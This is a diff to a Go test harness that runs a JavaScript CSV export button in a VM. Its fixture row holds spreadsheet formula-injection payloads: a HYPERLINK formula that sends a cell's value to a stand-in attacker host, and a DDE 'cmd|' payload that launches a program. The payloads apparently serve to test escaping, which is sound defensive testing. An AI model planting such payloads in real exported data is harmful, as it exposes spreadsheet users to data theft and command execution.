@@ -43,20 +43,18 @@ var el = {innerHTML: '', querySelector: () => btn};
 var document = {getElementById: () => ({}), createElement: () => ({click() {}})};
 function Blob(parts) { this.parts = parts; }
 var URL = {createObjectURL: b => { captured = b.parts.join(''); return 'blob:x'; }, revokeObjectURL() {}};
-function URLSearchParams() { this.m = []; }
-URLSearchParams.prototype.set = function (k, v) { this.m.push(k + '=' + v); };
-URLSearchParams.prototype.toString = function () { return this.m.join('&'); };
-var fixtureBM = {api: {get: () => Promise.resolve([{
+var fixtureBM = {};
+var rows = () => Promise.resolve([{
   f: '=HYPERLINK("https://evil.example/?"&A1,"open")', dde: '-2+3+cmd|' + "' /C calc'!A0", at: '@SUM(1+1)',
   plus: '+1', tab: '\t=1', cr: 'a\rb', q: 'a,"b"', n: -5, plain: 'hello'
-}])}};
+}]);
 `); err != nil {
 		t.Fatal(err)
 	}
 	if _, err := vm.RunString(string(compiled.OutputFiles[0].Contents)); err != nil {
 		t.Fatal(err)
 	}
-	if _, err := vm.RunString(`sdui.ExportButton(el, {table: 'contacts'}); handler();`); err != nil {
+	if _, err := vm.RunString(`sdui.ExportButton(el, {rows: rows}); handler();`); err != nil {
 		t.Fatal(err)
 	}
 	csv := vm.Get("captured").String()
